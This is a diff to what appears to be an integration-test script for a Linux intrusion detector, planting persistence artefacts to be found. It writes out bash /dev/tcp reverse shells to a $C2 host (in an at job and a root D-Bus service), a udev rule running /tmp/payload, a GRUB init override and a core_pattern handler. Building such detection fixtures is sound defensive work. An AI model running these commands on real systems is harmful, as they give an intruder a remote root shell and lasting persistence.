@@ -436,6 +436,72 @@ cat >/var/tmp/.cache/config.json <<EOF || oops "miner settings"
 EOF
 step "regular file among the device nodes in /dev"
 printf 'spoor-integration-test\n' >/dev/.udevdb-x || oops "/dev/.udevdb-x"
+# --- at job (PANIX --at) ---------------------------------------------------------------
+# Written the way at(1) writes it, so it works without the at package; no atd runs in
+# the test container, and the job is due in October 2033 (0x02000000 minutes).
+step "queued at job with a reverse shell"
+if [ -e /etc/debian_version ]; then atdir=/var/spool/cron/atjobs; else atdir=/var/spool/at; fi
+mkdir -p "$atdir"
+cat >"$atdir/a0000102000000" <<AT
+#!/bin/sh
+# atrun uid=0 gid=0
+# mail root 0
+umask 22
+HOME=/root; export HOME
+PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin; export PATH
+cd / || {
+	 echo 'Execution directory inaccessible' >&2
+	 exit 1
+}
+/bin/bash -c 'sh -i >& /dev/tcp/$C2/1337 0>&1'
+AT
+chmod 700 "$atdir/a0000102000000"
+echo "MARK atjob $atdir/a0000102000000"
+# --- device and D-Bus hooks (PANIX --udev, --dbus) -------------------------------------
+# No udev daemon runs in the test container and nothing calls the bus name, so both stay
+# dormant; /tmp/payload does not exist.
+step "udev rule that hands a /tmp script to at whenever a network interface appears"
+mkdir -p /etc/udev/rules.d
+echo 'SUBSYSTEM=="net", KERNEL!="lo", RUN+="/usr/bin/at -M -f /tmp/payload now"' >/etc/udev/rules.d/10-backdoor.rules
+step "D-Bus service that starts a reverse shell script as root when its name is called"
+cat >/usr/local/bin/dbus-helper.sh <<DBUS
+#!/bin/bash
+bash -i >& /dev/tcp/$C2/1337 0>&1
+DBUS
+chmod 755 /usr/local/bin/dbus-helper.sh
+mkdir -p /usr/share/dbus-1/system-services /etc/dbus-1/system.d
+printf '[D-BUS Service]\nName=org.panix.persistence\nExec=/usr/local/bin/dbus-helper.sh\nUser=root\n' >/usr/share/dbus-1/system-services/org.panix.persistence.service
+cat >/etc/dbus-1/system.d/org.panix.persistence.conf <<'DBUS'
+<!DOCTYPE busconfig PUBLIC "-//freedesktop//DTD D-BUS Bus Configuration 1.0//EN" "http://www.freedesktop.org/standards/dbus/1.0/busconfig.dtd">
+<busconfig>
+  <policy user="root"><allow own="org.panix.persistence"/></policy>
+  <policy context="default"><allow send_destination="org.panix.persistence"/></policy>
+</busconfig>
+DBUS
+# --- programs the kernel starts (PANIX --grub; core_pattern as left by a container escape) ---
+# Only files: nothing here runs update-grub or sysctl, and /proc/sys is read-only in the
+# test container, so neither setting is ever applied. /grub-panix.sh is never executed.
+step "GRUB setting that makes a script the first program at boot"
+mkdir -p /etc/default/grub.d
+printf '#!/bin/sh\nexec /sbin/init\n' >/grub-panix.sh
+chmod 755 /grub-panix.sh
+# shellcheck disable=SC2016 # written literally, as PANIX does
+echo 'GRUB_CMDLINE_LINUX_DEFAULT="$GRUB_CMDLINE_LINUX_DEFAULT init=/grub-panix.sh"' >/etc/default/grub.d/99-panix.cfg
+step "sysctl file that makes a /tmp program the crash handler"
+mkdir -p /etc/sysctl.d
+echo 'kernel.core_pattern=|/tmp/.core-helper %p' >/etc/sysctl.d/99-core.conf
+# --- reverse shell (a shell whose input and output are a TCP connection) ---------------
+# The "attacker" is a local socat listener that says nothing, so the shell only waits.
+if command -v socat >/dev/null 2>&1 && command -v bash >/dev/null 2>&1; then
+	step "reverse shell: bash wired to a TCP connection to 127.0.0.1:4446"
+	(socat TCP-LISTEN:4446,bind=127.0.0.1,reuseaddr,fork EXEC:"sleep 86400" >/dev/null 2>&1 &)
+	sleep 1
+	(setsid bash -c 'exec bash -i >& /dev/tcp/127.0.0.1/4446 0>&1' >/dev/null 2>&1 &)
+	sleep 1
+	echo "MARK revshell tcp|to|127.0.0.1:4446"
+else
+	echo "SKIP revshell no socat or bash"
+fi
 # --- login records (a guessed password, and a log cleaner) ---------------------------
 # What a server with password logins shows after a guess succeeded: sixty refused
 # passwords from one address (203.0.113.50, TEST-NET-3) for the usual names, then one
